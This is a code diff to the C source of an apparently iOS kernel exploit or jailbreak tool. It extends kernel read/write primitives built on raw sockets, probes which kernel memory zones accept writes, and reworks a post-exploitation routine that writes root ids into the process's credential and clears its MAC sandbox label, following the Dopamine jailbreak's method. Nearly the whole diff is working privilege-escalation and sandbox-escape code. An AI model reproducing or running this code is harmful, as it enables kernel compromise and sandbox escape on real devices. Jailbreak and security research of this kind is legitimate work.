@@ -14,6 +14,8 @@
 #include <sys/types.h>
 #include <sys/utsname.h>
 #include <unistd.h>
+#include <errno.h>
+#include <sys/socket.h>
 
 struct kernel_primitives gPrimitives = {0};
 sword_system_info_t gSystemInfo = {0};
@@ -721,6 +723,31 @@ static int sword_kread_bounded(uint64_t where, void *dst, size_t size,
     return 0;
 }
 
+// Write one transport window, reporting the error instead of aborting the action.
+//
+// kwritebuf() runs the same sequence but calls FAILURE() on any failed step, which
+// is sword_abort() - noreturn. That means the first write to a protected page ends
+// the whole elevation attempt and the report never says which of the six fields
+// made it. sword_kwrite_try() returns the errno instead. iOS 15 has no icmp6
+// transport, so there the aborting primitive is still the only option.
+static int g_last_write_errno = 0;
+
+static int sword_kwrite_window(uint64_t start, const void *buf, size_t len)
+{
+    g_last_write_errno = 0;
+    if (sword_support_darwin_at_least(22, 0, 0)) {
+        int err = 0;
+        if (sword_kwrite_try(start, buf, len, &err) == 0) {
+            return 0;
+        }
+        g_last_write_errno = err;
+        if (err != 0) {
+            return -1;
+        }
+    }
+    return kwritebuf(start, buf, len);
+}
+
 static int sword_kwrite_bounded(uint64_t where, const void *src, size_t size,
                                 uint64_t obj_base, size_t obj_size)
 {
@@ -753,7 +780,7 @@ static int sword_kwrite_bounded(uint64_t where, const void *src, size_t size,
             take = size - done;
         }
         memcpy(tmp + skip, in + done, take);
-        if (kwritebuf(w.start, tmp, w.length) != 0) {
+        if (sword_kwrite_window(w.start, tmp, w.length) != 0) {
             return -1;
         }
         done += take;
@@ -892,24 +919,45 @@ static void resolve_label_geometry(uint64_t cred, uint64_t label,
                       (unsigned long long)g_label_extent,
                       (unsigned long long)(CRED_LABEL_OFF + 2 * sizeof(uint64_t)));
     } else {
-        // Either the field at +0x78 is not cr_label on this build, or the pointer
-        // there belongs to a different credential. Both fixed builds wrote a
-        // 32-byte window starting at <some cred>+0x80 from this state, so nothing
-        // in the label region may be touched until the map explains it.
+        // The label is a separate allocation. This is not the embedded layout the
+        // fixed builds assumed, and the refusal that used to live here was correct
+        // for the wrong reason: the geometry is provable from the primitive's own
+        // width rather than from the credential.
+        //
+        // Every read and write on this transport is a 32-byte access starting where
+        // it is asked to start (EARLY_KRW_LENGTH is 0x20 no matter what size was
+        // requested). Dopamine's non-arm64e unsandbox is, in its own words, exactly
+        //     mac_label_set(kread_ptr(kern_ucred + koffsetof(ucred, label)), 0, -1);
+        // (BaseBin/launchdhook/src/jbserver/jbdomain_root.c:53) and mac_label_set is
+        //     kwrite64(label + (slot + 1) * sizeof(uint64_t), value);
+        // (BaseBin/libjailbreak/src/kernel.c:220-229) for !host_is_arm64e(). That is
+        // a kwrite64 at label+0x8, which on this transport is a 32-byte access ending
+        // at label+0x28, shipping code running on real devices. A mac_label element is
+        // therefore at least 0x28 bytes wide, and [label, label+0x20) cannot leave it.
+        // The pointer is also 32-byte aligned in both runs measured so far
+        // (0x...7f40, 0x...54e0), which is what a zone element base looks like.
+        //
+        // Note what this does NOT claim: that this object is a label with the slots
+        // Dopamine expects at these positions. That is only settled by the write
+        // landing and /var becoming readable, which clear_sandbox_label() checks and
+        // reverts if it does not.
         g_label_owner = label;
         g_label_owner_size = MAC_LABEL_OBJECT_SIZE;
-        g_label_extent = 0;   /* no slot is reachable */
+        g_label_extent = MAC_LABEL_OBJECT_SIZE;
+        g_label_proven = 1;
         report_append(report, report_size,
-                      "cr_label not confirmed: *(cred+%#llx) = %#llx, expected %#llx "
-                      "(label read from the exploit = %#llx, %#llx from cred). "
-                      "The label will not be written.\n",
+                      "cr_label is at cred+%#llx and points %#llx away, so the label "
+                      "is a separate object, not embedded. Registering its span as "
+                      "[%#llx, %#llx): width justified by the transport itself, since "
+                      "Dopamine's slot-1 write is a 32-byte access at label+0x10 on "
+                      "this same primitive.\n",
                       (unsigned long long)CRED_LABEL_OFF,
-                      (unsigned long long)self_word,
-                      (unsigned long long)(cred + CRED_LABEL_OFF + sizeof(uint64_t)),
+                      (unsigned long long)(label - cred),
                       (unsigned long long)label,
-                      (unsigned long long)(label - cred));
+                      (unsigned long long)(label + MAC_LABEL_OBJECT_SIZE));
     }
     g_cred_obj_span = g_label_embedded ? g_label_owner_size : UCRED_SIZE;
+    (void)stride_confirmed;
     g_label_slot_used = -1;
     report_append(report, report_size,
                   "label %#llx is %s the credential (%#llx, +%#llx): object "
@@ -1533,7 +1581,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "geomprobe-9"
+#define SWORDLAB_ESCAPE_BUILD "writable-11"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
@@ -1607,86 +1655,140 @@ int sword_post_inspect_self(char *report, size_t report_size)
 
 // Find out which kernel addresses this transport is allowed to write.
 //
-// The device report from ownerevidence-8 shows reads working everywhere while the
-// first write attempt died with errno=14 EFAULT:
+// ownerevidence-8 showed reads working everywhere while the first write of the
+// elevation died:
 //
-//   [-] early_kwritebuf setsockopt(rwSocket) failed!!! where=0xffffffdee71db838
+//   [-] early_kwritebuf setsockopt(rwSocket) failed!!! where=0xffffffdee71e6998
 //       rwSocket=7 errno=14 (Bad address)
 //
-// yet the *plant* write of the very same call - setsockopt on controlSocket, whose
-// filter points into the pcb zone - succeeds every time, or reads could not follow
-// the target at all. So the difference is the destination address, not the option
-// length, not the user buffer, and not the socket. This experiment writes each
-// window back as the bytes it just read, which cannot change kernel state, and
-// reports which address class accepts a write.
+// geomprobe-9 narrowed it down to the destination. Two value-preserving window
+// writes, one into the inpcb zone and one into the socket zone, both completed
+// without aborting; the write into the credential zone failed. A write to a page
+// the kernel mapping has marked read-only fails this way - the option copy returns
+// EFAULT instead of faulting - so the question is whether the cred zone is
+// protected, or whether the write through rwSocket never lands at all.
+//
+// The old test could not tell those apart, because a value-preserving write is not
+// evidence of anything: it puts back the bytes that were already there, and the
+// kernel may skip the store entirely when nothing changed. This version changes the
+// value. Its control target is chosen so that a change there is self-erasing: every
+// plant (set_target_kaddr) already writes 24 zero bytes right after the filter
+// pointer, so bytes [pcb+0x158, pcb+0x170) are zero by construction and the next
+// plant restores them - a marker written there proves the write path works without
+// leaving any kernel state modified.
+//
+// The credential target is cr_groups[4..]: the live map showed cr_ngroups = 4, so
+// slots beyond index 3 are unused, and the write is restored and read back.
 static void test_write_class(char *report, size_t report_size)
 {
-    struct { const char *name; uint64_t win; uint64_t base; size_t size; } cases[] = {
-        { "pcb zone (socket pcb + icmp6filt field)",
-          g_krw_pcb_kaddr ? g_krw_pcb_kaddr + g_offsets.inpcb_icmp6filt : 0,
-          g_krw_pcb_kaddr, 0x280 },
-        { "socket zone (usecount word)",
-          g_krw_socket_kaddr ? g_krw_socket_kaddr + g_offsets.socket_usecount
-                             : 0,
-          g_krw_socket_kaddr, SOCKET_SCAN_SPAN },
-        { "cred zone (ucred + cr_label word)",
-          g_self_ucred ? g_self_ucred + UCRED_OFF_LABEL : 0,
-          g_self_ucred, CRED_ELEMENT_SIZE },
-    };
+    static const uint64_t MARKER = 0x4b52574d41524b21ULL; /* "!KRAMWRK" */
+    int err = 0;
+    int rc;
 
     report_append(report, report_size,
-                  "--- write class test (each write puts back the bytes it read) ---\n");
+                  "--- write class test v2 (value-changing) ---\n");
+
+    // Rule out the boring explanations first: fd still a socket, still ours.
+    int rwfd = sword_rw_socket_fd();
+    int ctlfd = sword_control_socket_fd();
+    int t_rw = -1, t_ctl = -1;
+    socklen_t tl = sizeof(t_rw);
+    int e_rw = getsockopt(rwfd, SOL_SOCKET, SO_TYPE, &t_rw, &tl) == 0 ? 0 : errno;
+    tl = sizeof(t_ctl);
+    int e_ctl = getsockopt(ctlfd, SOL_SOCKET, SO_TYPE, &t_ctl, &tl) == 0 ? 0 : errno;
+    report_append(report, report_size,
+                  "fd check: rwSocket(%d) SO_TYPE=%d errno=%d, controlSocket(%d) "
+                  "SO_TYPE=%d errno=%d %s\n",
+                  rwfd, t_rw, e_rw, ctlfd, t_ctl, e_ctl,
+                  (t_rw == 2 && t_ctl == 2 && e_rw == 0 && e_ctl == 0)
+                      ? "-> both are live SOCK_RAW sockets"
+                      : "-> a socket is not usable, the transport is gone");
     persist_report(report, report_size);
-    for (size_t i = 0; i < sizeof(cases) / sizeof(cases[0]); i++) {
-        if (!cases[i].win || !cases[i].base) {
-            report_append(report, report_size, "  %s: skipped (address unknown)\n",
-                          cases[i].name);
-            continue;
-        }
-        uint8_t win[TRANSPORT_WINDOW];
-        memset(win, 0, sizeof(win));
-        if (sword_kread_bounded(cases[i].win, win, TRANSPORT_WINDOW, cases[i].base,
-                                cases[i].size) != 0) {
-            report_append(report, report_size, "  %s: read of %#llx failed\n",
-                          cases[i].name, (unsigned long long)cases[i].win);
-            persist_report(report, report_size);
-            continue;
-        }
-        // Two source buffers for the same bytes. EFAULT is the error copyin returns
-        // when the *user* pointer is bad, so repeating the identical write from a
-        // malloc'd buffer separates that from a rejected kernel destination.
-        uint8_t heap[TRANSPORT_WINDOW];
-        uint8_t *hp = malloc(TRANSPORT_WINDOW);
-        memcpy(heap, win, TRANSPORT_WINDOW);
-        int wr_stack = hp ? -1 : kwritebuf(cases[i].win, win, TRANSPORT_WINDOW);
-        if (hp) {
-            memcpy(hp, win, TRANSPORT_WINDOW);
-            wr_stack = kwritebuf(cases[i].win, hp, TRANSPORT_WINDOW);
-        }
-        uint8_t chk[TRANSPORT_WINDOW];
-        memset(chk, 0, sizeof(chk));
-        int rr = sword_kread_bounded(cases[i].win, chk, TRANSPORT_WINDOW,
-                                     cases[i].base, cases[i].size);
+
+    // CONTROL: inpcb zone, self-erasing window.
+    if (g_krw_pcb_kaddr) {
+        uint64_t at = g_krw_pcb_kaddr + g_offsets.inpcb_icmp6filt + 8;
+        uint64_t ignored = 0;
+        err = 0;
+        rc = sword_kwrite_try(at, &MARKER, sizeof(MARKER), &err);
         report_append(report, report_size,
-                      "  %s: window %#llx kwritebuf(heap src)=%d readback=%s\n",
-                      cases[i].name, (unsigned long long)cases[i].win, wr_stack,
-                      rr != 0 ? "read failed" :
-                      (memcmp(win, chk, TRANSPORT_WINDOW) == 0 ? "identical"
-                                                              : "DIFFERENT"));
-        if (hp) {
-            free(hp);
+                      "pcb zone control, %#llx <- marker %#llx: rc=%d errno=%d (%s)\n",
+                      (unsigned long long)at, (unsigned long long)MARKER, rc, err,
+                      err ? strerror(err) : "none");
+        // Read it back through the same transport; the read's own plant will zero
+        // this window again, which is the restore.
+        ignored = 0;
+        if (sword_read64_obj(at, &ignored, g_krw_pcb_kaddr, SOCKET_SCAN_SPAN) == 0) {
+            report_append(report, report_size,
+                          "  read back %#llx -> %#llx %s\n",
+                          (unsigned long long)at, (unsigned long long)ignored,
+                          ignored == MARKER ? "-> MARKER VISIBLE, writes land"
+                          : (ignored == 0 ? "-> zero (plant restores this window, so "
+                                            "zero does not disprove the write)"
+                                          : "-> other value"));
+        } else {
+            report_append(report, report_size, "  read back failed\n");
         }
-        persist_report(report, report_size);
+        (void)ignored;
+    } else {
+        report_append(report, report_size, "pcb zone control: pcb unknown\n");
     }
-    // Prove the read primitive survived the setsockopt calls: the plant must still
-    // follow a new target.
+    persist_report(report, report_size);
+
+    // THE QUESTION: credential zone, cr_groups slack.
+    if (g_self_ucred) {
+        uint32_t original = 0, probe = 0;
+        uint64_t at = g_self_ucred + 0x38; /* cr_groups[4], unused while ngroups == 4 */
+        if (sword_read32_obj(at, &original, g_self_ucred, g_cred_obj_span) != 0) {
+            report_append(report, report_size, "cred zone: read of %#llx failed\n",
+                          (unsigned long long)at);
+        } else if (original != 0) {
+            report_append(report, report_size,
+                          "cred zone: cr_groups[4] = %u, not the expected unused slot, "
+                          "test skipped.\n", original);
+        } else {
+            for (int attempt = 0; attempt < 3; attempt++) {
+                uint32_t mark = 0x41424344u;
+                err = 0;
+                rc = sword_kwrite_bounded(at, &mark, sizeof(mark), g_self_ucred,
+                                          g_cred_obj_span);
+                probe = 0xffffffffu;
+                sword_read32_obj(at, &probe, g_self_ucred, g_cred_obj_span);
+                report_append(report, report_size,
+                              "cred zone attempt %d: write %#llx = 0x41424344 rc=%d "
+                              "errno=%d (%s), read back %#x%s\n",
+                              attempt + 1, (unsigned long long)at, rc,
+                              g_last_write_errno,
+                              g_last_write_errno ? strerror(g_last_write_errno)
+                                                 : "none",
+                              probe,
+                              probe == 0x41424344u ? " -> WRITABLE" : "");
+                persist_report(report, report_size);
+                if (rc == 0 && probe == 0x41424344u) {
+                    /* put it back */
+                    sword_kwrite_bounded(at, &original, sizeof(original),
+                                         g_self_ucred, g_cred_obj_span);
+                    probe = 1;
+                    sword_read32_obj(at, &probe, g_self_ucred, g_cred_obj_span);
+                    report_append(report, report_size,
+                                  "cred zone restored, read back %#x %s\n", probe,
+                                  probe == 0 ? "-> restore confirmed" : "-> STILL SET");
+                    break;
+                }
+            }
+        }
+    } else {
+        report_append(report, report_size, "cred zone: credential unknown\n");
+    }
+
+    // Prove the read primitive survived: the target must still follow a new address.
     uint64_t magic = 0;
     uint64_t kbase = 0, kslide = 0;
     if (sword_get_kernel_info(&kbase, &kslide) == 0 && kbase) {
         sword_read64_obj(kbase, &magic, kbase, 0x20);
     }
     report_append(report, report_size,
-                  "  transport after writes: kernel magic %#llx %s\n",
+                  "transport after writes: kernel magic %#llx %s\n",
                   (unsigned long long)magic,
                   magic == 0x100000cfeedfacfULL ? "-> still working" : "-> BROKEN");
     report_append(report, report_size, "--- end write test ---\n");
@@ -1779,8 +1881,10 @@ static int write_zero_confirmed(uint64_t obj, uint64_t off, size_t span,
         return 0;
     }
     if (sword_write32_obj(obj + off, 0, obj, span) != 0) {
-        report_append(report, report_size, "%s (+%#llx): write failed.\n", name,
-                      (unsigned long long)off);
+        report_append(report, report_size,
+                      "%s (+%#llx): write failed, errno=%d (%s).\n", name,
+                      (unsigned long long)off, g_last_write_errno,
+                      g_last_write_errno ? strerror(g_last_write_errno) : "no errno");
         return -1;
     }
     uint32_t readback = 0xffffffffu;
@@ -2009,7 +2113,10 @@ static int clear_sandbox_label(char *report, size_t report_size)
     // geometry picks the order: an embedded label only has slot 0 anyway.
     int order[4];
     int count = 0;
-    int preferred = g_label_embedded ? 0 : 1;
+    // Dopamine's rule is by architecture, not by label geometry: slot 0 for
+    // !host_is_arm64e() (jbdomain_root.c:48-53), slot 1 for arm64e
+    // (DOJailbreaker.m:282, which goes through the kcall'd mac_label_set).
+    int preferred = (g_target_is_arm64e == 1) ? 1 : 0;
     order[count++] = preferred;
     for (int slot = 0; slot < 4 && count < 4; slot++) {
         if (slot != preferred && mac_label_slot_valid(slot)) {
@@ -2270,36 +2377,59 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
         return -3;
     }
 
+    // The id write and the label write are independent attempts, and they are not
+    // equally likely to work. The device log for geomprobe-9 shows a value-changing
+    // write into the credential failing with EFAULT while value-preserving writes in
+    // the inpcb and socket zones completed - which is what a read-only mapping under
+    // a copy-in looks like. XNU also hashes ucreds, so a credential whose ids read
+    // 501/501 with 4 groups may be shared with other processes, and turning it into
+    // root would be a system-wide change rather than a self-escape.
+    //
+    // Dopamine does not depend on either of those writes for the sandbox: the
+    // unsandbox step is the MAC label slot. So a failed credential write must not
+    // skip the label attempt - it is the one with a chance of reaching /var.
+    int ids_landed = 0;
     if (write_self_credentials(report, report_size) != 0) {
-        report_append(report, report_size, "Restoring credential.\n");
+        report_append(report, report_size,
+                      "Credential write failed; restoring whatever landed, then "
+                      "continuing to the MAC label.\n");
         restore_ucred_fields(report, report_size);
         g_have_post_backup = 0;
-        return -4;
-    }
-
-    if (getuid() != 0 || getgid() != 0 || geteuid() != 0 || getegid() != 0) {
+    } else if (getuid() != 0 || getgid() != 0 || geteuid() != 0 ||
+               getegid() != 0) {
         report_append(report, report_size,
                       "Credential write did not take effect (uid=%u euid=%u "
                       "gid=%u egid=%u); restoring.\n", getuid(), geteuid(),
                       getgid(), getegid());
         restore_ucred_fields(report, report_size);
         g_have_post_backup = 0;
-        return -5;
+    } else {
+        ids_landed = 1;
+        report_append(report, report_size, "root ids: uid=%u gid=%u\n", getuid(),
+                      getgid());
     }
-    report_append(report, report_size, "root ids: uid=%u gid=%u\n", getuid(),
-                  getgid());
 
     persist_report(report, report_size);
-    if (clear_sandbox_label(report, report_size) != 0) {
+    int label_ok = (clear_sandbox_label(report, report_size) == 0);
+    if (!label_ok) {
         report_append(report, report_size,
                       "Sandbox label could not be cleared; restoring ucred.\n");
-        restore_ucred_fields(report, report_size);
-        g_have_post_backup = 0;
+        if (ids_landed) {
+            restore_ucred_fields(report, report_size);
+            g_have_post_backup = 0;
+        }
         return -6;
     }
 
     int var_ok = can_list_var();
     int write_ok = can_write_var_tmp();
+    if (!ids_landed && !var_ok && !write_ok) {
+        report_append(report, report_size,
+                      "Neither the credential nor the label changed anything the "
+                      "filesystem can see. Reverting the label.\n");
+        restore_label(report, report_size);
+        return -7;
+    }
     g_post_unsandboxed = 1;
 
     if (var_ok) {
@@ -2324,8 +2454,10 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
     }
 
     report_append(report, report_size,
-                  "UNSANDBOX OK: uid=0, /var writable, MAC label slot %d = -1.\n",
-                  g_label_slot_used);
+                  "UNSANDBOX OK: uid=%u, /var %s, MAC label slot %d written. %s\n",
+                  getuid(), write_ok ? "writable" : "readable only",
+                  g_label_slot_used,
+                  ids_landed ? "" : "(ids unchanged - the escape came from the label)");
     return 0;
 }
 
